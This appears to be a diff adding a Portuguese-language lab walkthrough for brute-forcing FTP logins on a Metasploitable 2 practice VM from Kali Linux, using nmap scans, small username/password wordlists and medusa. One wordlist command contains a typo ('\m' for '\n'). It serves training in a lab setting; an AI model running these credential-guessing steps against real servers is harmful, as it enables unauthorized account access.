@@ -1,0 +1,40 @@
+Ataque força bruta em FTP
+Passo 01: Instalação 
+Baixar VirtualBox, Kali Linux e Metasploitable 2
+
+Passo 02:  Inicialização 
+Executar o Kali Linux e Metasploitable 2
+
+Passo 03: IP da MV do Metasploitable2
+Descobrir o IP da maquina que possui o Metasploitable 2, para isso executamos:
+ip a
+
+Passo 04: Descobrir portas abertas
+Utilizamos o nmap para descobrimos portas abertas utilizando o comando:
+nmap -sV -p (portas) (ip)
+
+Passo 05: Verificação de Conexão com FTP
+Verificar se a maquina esta aceitando FTP, para isso utilizamos os comandos:
+ftp (ip)
+
+caso o FTP conectar a gente pode realizar o login, mas por agora não sabemos o usuário e senha. o próximo passo sera criar uma lista de possíveis usuários e senhas.
+
+Passo 06:Arquivos de usuários/senhas comuns
+para isso criamos um arquivo para users utilizando o seguinte comando:
+echo -e 'user\mnsfadmin\nadmin\nroot' > users.txt  
+
+e outro para passwords utilizando o seguinte comando:
+echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
+
+após utilizamos estes comandos, podemos acessar estes arquivos em /home/kali
+
+Passo 07:Ataque com Lista de Arquivos
+agora com os arquivos criados podemos partir para o ataque, utilizando este comando:
+medusa -h (ip) -U users.txt -P pass.txt -M ftp -t 6
+podemos atacar utilizando os arquivos que acabamos de criar. caso consiga invadir ira aparecer uma mensagem de sucesso.
+
+Passo 08: Verificação
+Caso der sucesso ele ira falar qual foi o login e senha utilizado no ataque, podemos utilizar isso no FTP.
+para verificamos é so utilizar:
+ftp (ip)
+e colocar a senha e o usuário, caso der sucesso ira aparecer 230 Login Successful
